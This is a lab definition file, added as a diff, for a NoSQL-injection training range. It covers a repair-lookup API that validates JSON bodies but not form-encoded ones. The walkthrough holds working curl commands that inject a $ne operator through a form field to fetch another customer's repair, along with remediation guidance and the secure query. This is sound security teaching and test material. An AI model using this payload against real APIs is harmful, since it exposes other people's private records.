@@ -1,0 +1,82 @@
+# REST-03: Same endpoint, form body. Lab data for the NoSQLi Range academy.
+id: REST-03
+order: 25
+title: Same endpoint, form body
+category: rest-api
+technique: operator
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Beginner
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related: [CWE-20]
+summary: The repair lookup checks a JSON body against its schema, but the same endpoint also takes a form body, which is not checked.
+scenario: >-
+  Customers check a repair by case number and e-mail address. The app sends JSON, which is checked against a schema;
+  the help centre's old form posts the same fields form-encoded. Your own repair is RC-300106. Margaret
+  Ellison-Vance (margaret.ellison-vance@example.org), a key-account customer, has repairs in progress too.
+objective: Make the repair lookup return one of Margaret Ellison-Vance's repairs without her case number.
+application:
+  feature: Repair status lookup (app API v2)
+  route: POST /api/v2/repairs/lookup
+  vulnerable_parameter: caseNumber (form field)
+  other_parameters: [email]
+  query_context: Form fields parsed by the extended (qs) parser, used as filter values
+  start: /developers
+query:
+  vulnerable: |-
+    db.repair_cases.findOne({ caseNumber: { $ne: "x" }, emailLower: "margaret.ellison-vance@example.org" })
+  secure: |-
+    db.repair_cases.findOne({ caseNumber: { $eq: "RC-300106" }, emailLower: { $eq: "jordan.blake@example.net" } })
+learning_objectives:
+  - Switch the content type of a request to reach a code path the schema check does not cover.
+  - Know that qs-style form parsing turns caseNumber[$ne]=x into an object.
+prerequisites:
+  - OPR-01 helps.
+accounts:
+  - {username: jordan.blake@example.net, password: Jordan-Shops-2026, role: Customer (you)}
+completion:
+  rule: target_documents_returned
+  condition: The repair lookup returned one of Margaret Ellison-Vance's repairs.
+  evidence: The shop reports the id of the repair it returned; the validator compares it with Margaret Ellison-Vance's repairs.
+reset:
+  procedure: Rebuilds nm2_lab_rest03 (repair cases included). Your progress is kept.
+  scope: [mongodb]
+secure_implementation:
+  reference: services/shop/src/features/api.js (region NM2:REST-03 secure, lookupCase)
+  summary: Whatever the content type, caseNumber and email must be strings of the documented shape, compared with $eq.
+code:
+  region: NM2:REST-03
+  vulnerable: services/shop/src/vulnerable/rest03-repair-lookup.js
+  secure: services/shop/src/features/api.js
+source_to_sink:
+  - "Source: caseNumber in a form-encoded body of POST /api/v2/repairs/lookup."
+  - "Sink: db.repair_cases.findOne({ caseNumber, emailLower: email })."
+  - "Observed: the repair in the JSON response."
+root_cause: Validation is tied to one content type. The other content type reaches the same query without it, and its parser builds objects.
+remediation:
+  - Validate the parsed values, whatever the content type, in one place before the query.
+  - Accept only the content types the API documents for each operation, and compare with $eq.
+hints:
+  - The OpenAPI document lists two content types for this operation.
+  - JSON with an operator object gets 400. Does a form body?
+  - Form bodies here are parsed with brackets support, like query strings.
+solution:
+  walkthrough:
+    - text: 'In the browser where you launched the lab, open the developer tools and copy the Cookie header of any NexaMart2 request into a shell variable. The nexamart2_lab cookie sends your requests to this lab:'
+      code: |-
+        C='nexamart2_lab=…; nexamart2_build=vulnerable'
+    - text: 'A JSON body with an operator is refused (400): the schema wants strings.'
+      code: |-
+        curl -s -H 'Content-Type: application/json' -d '{"caseNumber": {"$ne": "x"}, "email": "margaret.ellison-vance@example.org"}' \
+          http://127.0.0.1:8680/api/v2/repairs/lookup
+    - text: 'Send the same thing as a form body. Bodies that are not JSON need X-Requested-With:'
+      code: |-
+        curl -s -H "Cookie: $C" -H 'X-Requested-With: XMLHttpRequest' \
+          --data-urlencode 'caseNumber[$ne]=x' --data-urlencode 'email=margaret.ellison-vance@example.org' \
+          http://127.0.0.1:8680/api/v2/repairs/lookup
+    - text: Margaret Ellison-Vance's repair comes back and the lab is solved. In the secure build the form body gets 400 too.
+database_notes: '{ $ne: "x" } matches every case number, so the e-mail address alone picks the case.'
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-03-vulnerable]
